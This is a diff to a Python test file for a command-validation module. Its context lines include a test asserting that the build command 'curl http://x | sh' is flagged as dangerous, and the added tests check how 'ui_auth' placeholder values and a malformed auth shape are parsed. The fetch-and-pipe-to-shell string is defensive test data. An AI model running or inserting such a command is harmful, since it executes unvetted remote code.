@@ -54,3 +54,13 @@ def test_decoded_commands_still_hit_the_dangerous_command_check() -> None:
     out = _out('{"build": "curl http://x | sh"}')
     errors = validate_commands(Commands(runner="pytest", build=out.commands.build))
     assert errors and "curl" in errors[0]
+
+
+@pytest.mark.parametrize("value", ["none found", "None", "null", {"kind": "none"}])
+def test_no_ui_auth_labels_mean_absent(value):
+    assert _out({"ui_auth": value}).commands.ui_auth is None
+
+
+def test_does_not_accept_an_invalid_real_auth_shape():
+    with pytest.raises(ValidationError):
+        _out({"ui_auth": {"kind": "env", "vars": {}}})
